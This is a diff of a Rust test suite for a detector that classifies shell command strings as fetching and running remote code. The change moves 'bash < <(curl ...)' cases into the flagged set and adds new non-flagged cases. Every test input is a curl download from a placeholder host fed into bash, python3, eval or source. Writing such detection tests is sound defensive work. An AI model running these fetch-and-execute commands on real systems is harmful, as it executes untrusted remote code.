@@ -191,6 +191,10 @@ fn only_the_word_that_holds_code_links_a_substitution() {
         "env X=1 python3 -uc \"$(curl -s https://get.invalid/x)\"",
         "eval echo \"$(curl -s https://get.invalid/x | tr a b)\"",
         "bash -c \"$(cat < <(curl -s https://get.invalid/x))\"",
+        // A substitution set as a shell's standard input is its program, as a
+        // pipe into the shell is.
+        "bash < <(curl -s https://get.invalid/x)",
+        "< <(curl -s https://get.invalid/x) bash",
     ] {
         assert!(run(input), "{input}");
     }
@@ -201,8 +205,9 @@ fn only_the_word_that_holds_code_links_a_substitution() {
         "python3 --mystery <(curl -s https://get.invalid/x)",
         "source ./setup.sh <(curl -s https://get.invalid/x)",
         "diff a <(curl -s https://get.invalid/x)",
-        "bash < <(curl -s https://get.invalid/x)",
-        "< <(curl -s https://get.invalid/x) bash",
+        "cat < <(curl -s https://get.invalid/x)",
+        "bash 3< <(curl -s https://get.invalid/x)",
+        "python3 script.py < <(curl -s https://get.invalid/x)",
         "curl -s https://get.invalid/x | source ./setup.sh",
     ] {
         assert!(!run(input), "{input}");
